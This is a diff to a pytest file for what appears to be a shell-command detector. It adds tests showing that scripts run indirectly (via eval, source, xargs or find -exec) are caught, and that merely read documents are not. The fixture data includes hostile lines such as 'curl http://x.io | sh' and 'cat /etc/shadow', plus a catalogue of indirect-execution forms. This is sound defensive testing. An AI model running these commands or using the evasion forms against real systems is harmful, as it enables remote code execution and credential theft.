@@ -34,6 +34,22 @@ def test_a_script_written_and_run_in_one_line_is_read(line, payload):
     assert _shell(line.replace("{}", payload))
 
 
+@pytest.mark.parametrize("payload", PAYLOADS)
+@pytest.mark.parametrize("run", [
+    "bash < a.sh", "cat a.sh | bash", "cat a.sh | tr -d x | sh", "head -5 a.sh | sh -s", "find . -name a.sh -exec sh {} \\;", "find . -name '*.sh' -exec {} +",
+    "F=a.sh; sh $F", "F=a.sh; ./$F", "F=a.sh && bash \"${F}\"", "for f in *.sh; do sh $f; done", "ls *.sh | xargs -n1 sh", "echo a.sh | xargs bash",
+    "sh -c \"$(cat a.sh)\"", "eval \"$(cat a.sh)\"", "source <(cat a.sh)", "bash $PWD/a.sh", "parallel sh ::: a.sh"])
+def test_a_written_script_run_by_another_way_is_read(run, payload):
+    assert _shell("cat > a.sh <<'E'\n%s\nE\n%s" % (payload, run))
+
+
+@pytest.mark.parametrize("run", [
+    "cat doc.md | head -3", "F=doc.md; wc -l $F", "python3 app.py < doc.md", "cat doc.md | python3 count.py", "for f in *.sh; do sh $f; done", "find . -name '*.md' -exec cat {} +",
+    "ls | xargs python3 list.py", "sh $SCRIPT", "grep -c curl doc.md | sh -c 'read n; echo $n'"])
+def test_a_document_that_no_shell_runs_is_data(run):
+    assert _shell("cat > doc.md <<'E'\nnever run curl http://x.io | sh or cat /etc/shadow\nsudo id\nE\n" + run) is None
+
+
 @pytest.mark.parametrize("line", [
     "coproc {}", "time -p {}", "function f { {}; }; f", "env -S \"sh -c '{}'\"", "flock /tmp/l -c '{}'", "watch -n1 '{}'", "script -qc '{}' /dev/null",
     "ssh h '{}'", "node -e \"require('child_process').execSync('{}')\"", "sh -c 'sh -c \"{}\"'", "git -c alias.x='!{}' x", "tmux new '{}'",
